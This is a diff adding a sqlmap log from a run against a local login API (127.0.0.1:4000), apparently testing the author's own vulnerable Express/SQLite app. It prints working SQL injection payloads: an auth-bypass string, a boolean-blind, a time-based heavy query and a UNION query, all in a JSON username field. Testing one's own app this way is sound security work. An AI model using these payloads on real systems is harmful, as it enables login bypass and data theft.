@@ -1,0 +1,77 @@
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.9.10.4#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 19:36:09 /2025-10-19/
+
+[19:36:09] [INFO] fetched random HTTP User-Agent header value 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36' from file 'C:\Users\ismai\Masa�st�\webguard\backend\sqli-project\sqlmap\data\txt\user-agents.txt'
+[1/1] URL:
+GET http://127.0.0.1:4000/api/auth/login
+POST data: {"username":"' OR '1'='1","password":"pass"}
+do you want to test this URL? [Y/n/q]
+> Y
+[19:36:09] [INFO] testing URL 'http://127.0.0.1:4000/api/auth/login'
+JSON data found in POST body. Do you want to process it? [Y/n/q] Y
+[19:36:09] [INFO] using 'C:\Users\ismai\AppData\Local\sqlmap\output\results-10192025_0736pm.csv' as the CSV results file in multiple targets mode
+[19:36:09] [INFO] testing connection to the target URL
+[19:36:09] [INFO] checking if the target is protected by some kind of WAF/IPS
+[19:36:09] [INFO] testing if the target URL content is stable
+[19:36:09] [INFO] target URL content is stable
+[19:36:09] [WARNING] heuristic (basic) test shows that (custom) POST parameter 'JSON username' might not be injectable
+[19:36:09] [INFO] testing for SQL injection on (custom) POST parameter 'JSON username'
+[19:36:09] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[19:36:10] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause'
+[19:36:11] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT)'
+[19:36:12] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[19:36:13] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[19:36:13] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (comment)'
+[19:36:13] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (comment)'
+[19:36:14] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)'
+[19:36:14] [INFO] (custom) POST parameter 'JSON username' appears to be 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' injectable 
+[19:36:14] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'SQLite' 
+it looks like the back-end DBMS is 'SQLite'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[19:36:14] [INFO] testing 'Generic inline queries'
+[19:36:14] [INFO] testing 'SQLite inline queries'
+[19:36:14] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query - comment)'
+[19:36:14] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query)'
+[19:36:14] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[19:36:14] [INFO] testing 'SQLite > 2.0 OR time-based blind (heavy query)'
+[19:36:19] [INFO] (custom) POST parameter 'JSON username' appears to be 'SQLite > 2.0 OR time-based blind (heavy query)' injectable 
+[19:36:19] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[19:36:19] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[19:36:19] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[19:36:19] [INFO] target URL appears to have 3 columns in query
+[19:36:19] [INFO] (custom) POST parameter 'JSON username' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+[19:36:19] [WARNING] in OR boolean-based injection cases, please consider usage of switch '--drop-set-cookie' if you experience any problems during data retrieval
+(custom) POST parameter 'JSON username' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 505 HTTP(s) requests:
+---
+Parameter: JSON username ((custom) POST)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - comment)
+    Payload: {"username":"' OR '1'='1%' OR NOT 3334=3334-- fYxn","password":"pass"}
+
+    Type: time-based blind
+    Title: SQLite > 2.0 OR time-based blind (heavy query)
+    Payload: {"username":"' OR '1'='1%' OR 3916=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'Yxoa%'='Yxoa","password":"pass"}
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: {"username":"' OR '1'='1%' UNION ALL SELECT NULL,CHAR(113,120,106,113,113)||CHAR(83,68,99,65,113,112,111,82,85,83,79,120,72,78,81,83,99,85,90,100,83,110,117,67,114,79,100,100,101,118,109,66,115,100,112,83,77,90,118,101)||CHAR(113,122,120,106,113),NULL-- eVLl","password":"pass"}
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[19:36:19] [INFO] the back-end DBMS is SQLite
+web application technology: Express
+back-end DBMS: SQLite
+[19:36:19] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 168 times
+[19:36:19] [INFO] you can find results of scanning in multiple targets mode inside the CSV file 'C:\Users\ismai\AppData\Local\sqlmap\output\results-10192025_0736pm.csv'
+
+[*] ending @ 19:36:19 /2025-10-19/
+
+
